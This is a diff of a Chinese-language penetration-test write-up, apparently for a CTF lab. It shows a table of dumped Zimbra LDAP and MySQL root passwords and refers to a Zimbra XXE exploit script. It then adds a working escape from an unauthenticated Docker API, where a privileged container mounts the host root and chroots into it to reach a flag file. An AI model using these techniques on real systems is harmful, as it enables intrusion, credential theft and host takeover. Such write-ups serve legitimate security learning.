@@ -148,17 +148,17 @@ postfix:x:998:998::/opt/zimbra/postfix:
 
 提取核心信息
 
-| Key                                                                                      | Value                              |
-| :--------------------------------------------------------------------------------------- | :--------------------------------- |
-| mailboxd\_keystore\_password | JBFCoEpT                           |
-| ldap\_amavis\_password       | ZkXUdwQU                           |
-| ldap\_url                                                  | ldap://mail.b1ng0-bussines.com:389 |
-| ldap\_master\_url            | ldap://mail.b1ng0-bussines.com:389 |
-| zimbra\_user                                               | zimbra                             |
-| ldap\_replication\_password | ZkXUdwQU                           |
-| ldap\_root\_password       | ZkXUdwQU                           |
-| zimbra\_mysql\_password    | xcw.Lp6Q7epHKtTKoJy0LpaNk          |
-| mysql\_root\_password      | jXrhKQ.Gc9fQFpVzWSTb9UXtPRHikyz    |
+| Key                          | Value                              |
+| :--------------------------- | :--------------------------------- |
+| `mailboxd_keystore_password` | JBFCoEpT                           |
+| `ldap_amavis_password`       | ZkXUdwQU                           |
+| `ldap_url`                   | ldap://mail.b1ng0-bussines.com:389 |
+| `ldap_master_url`            | ldap://mail.b1ng0-bussines.com:389 |
+| `zimbra_user`                | zimbra                             |
+| `ldap_replication_password`  | ZkXUdwQU                           |
+| `ldap_root_password`         | ZkXUdwQU                           |
+| `zimbra_mysql_password`      | xcw.Lp6Q7epHKtTKoJy0LpaNk          |
+| `mysql_root_password`        | jXrhKQ.Gc9fQFpVzWSTb9UXtPRHikyz    |
 
 直接用脚本 [zimbra\_exploit.py](attachment/zimbra_exploit.py) 执行 Zimbra XXE 到 账户密码重置 流程
 
@@ -294,3 +294,61 @@ tcp        0      0 0.0.0.0:8443            0.0.0.0:*               LISTEN      
 ## 172.20.1.48 Redis unauthorized
 
 ## 172.20.1.48 Docker unauthorized
+
+直接映射对应的TCP端口出来（因为docker cli 不接受代理注入）
+
+```shell
+root@jmt-projekt:~/tools/chisel_1.10.1# docker -H tcp://127.0.0.1:2375 run --privileged -it --rm -v /:/tmp/hostss ubuntu:latest
+root@5e70156c662f:/# hostname && uname -a
+5e70156c662f
+Linux 5e70156c662f 5.4.0-122-generic #138-Ubuntu SMP Wed Jun 22 15:00:31 UTC 2022 x86_64 x86_64 x86_64 GNU/Linux
+root@5e70156c662f:/# chroot /tmp/hostss
+# hostname && uname -a
+5e70156c662f
+Linux 5e70156c662f 5.4.0-122-generic #138-Ubuntu SMP Wed Jun 22 15:00:31 UTC 2022 x86_64 x86_64 x86_64 GNU/Linux
+# exit
+root@5e70156c662f:/# chroot /tmp/hostss /bin/bash
+root@5e70156c662f:/# ls -laih
+total 72K
+      2 drwxr-xr-x  18 root root 4.0K Jun 26 20:23 .
+      2 drwxr-xr-x  18 root root 4.0K Jun 26 20:23 ..
+     13 lrwxrwxrwx   1 root root    7 Jul  5  2022 bin -> usr/bin
+ 131073 drwxr-xr-x   3 root root 4.0K Jul  5  2022 boot
+      2 drwxr-xr-x  17 root root 3.8K Jun 26 20:31 dev
+1048577 drwxr-xr-x  90 root root 4.0K Jun 26 20:24 etc
+     36 -rw-r--r--   1 root root   43 Oct 25  2022 flag
+ 393217 drwxr-xr-x   2 root root 4.0K Apr 15  2020 home
+     14 lrwxrwxrwx   1 root root    7 Jul  5  2022 lib -> usr/lib
+     15 lrwxrwxrwx   1 root root    9 Jul  5  2022 lib32 -> usr/lib32
+     16 lrwxrwxrwx   1 root root    9 Jul  5  2022 lib64 -> usr/lib64
+     17 lrwxrwxrwx   1 root root   10 Jul  5  2022 libx32 -> usr/libx32
+     11 drwx------   2 root root  16K Jul  5  2022 lost+found
+1179649 drwxr-xr-x   4 root root 4.0K Jul  5  2022 media
+ 655361 drwxr-xr-x   2 root root 4.0K Aug  1  2020 mnt
+ 786433 drwxr-xr-x   3 root root 4.0K Aug  8  2022 opt
+      1 dr-xr-xr-x 165 root root    0 Jun 26 20:23 proc
+ 393218 drwx------   5 root root 4.0K Oct 25  2022 root
+      2 drwxr-xr-x  25 root root  780 Jun 26 20:25 run
+     18 lrwxrwxrwx   1 root root    8 Jul  5  2022 sbin -> usr/sbin
+ 917506 drwxr-xr-x   2 root root 4.0K Aug  1  2020 srv
+      1 dr-xr-xr-x  13 root root    0 Jun 26 20:23 sys
+ 655362 drwxrwxrwt  10 root root 4.0K Jun 26 20:46 tmp
+ 655363 drwxr-xr-x  13 root root 4.0K Jul  5  2022 usr
+ 131075 drwxr-xr-x  11 root root 4.0K Jul  5  2022 var
+root@5e70156c662f:/# ifconfig 
+eth0: flags=4163<UP,BROADCAST,RUNNING,MULTICAST>  mtu 1500
+        inet 172.17.0.3  netmask 255.255.0.0  broadcast 172.17.255.255
+        ether 02:42:ac:11:00:03  txqueuelen 0  (Ethernet)
+        RX packets 11  bytes 866 (866.0 B)
+        RX errors 0  dropped 0  overruns 0  frame 0
+        TX packets 0  bytes 0 (0.0 B)
+        TX errors 0  dropped 0 overruns 0  carrier 0  collisions 0
+
+lo: flags=73<UP,LOOPBACK,RUNNING>  mtu 65536
+        inet 127.0.0.1  netmask 255.0.0.0
+        loop  txqueuelen 1000  (Local Loopback)
+        RX packets 0  bytes 0 (0.0 B)
+        RX errors 0  dropped 0  overruns 0  frame 0
+        TX packets 0  bytes 0 (0.0 B)
+        TX errors 0  dropped 0 overruns 0  carrier 0  collisions 0
+```
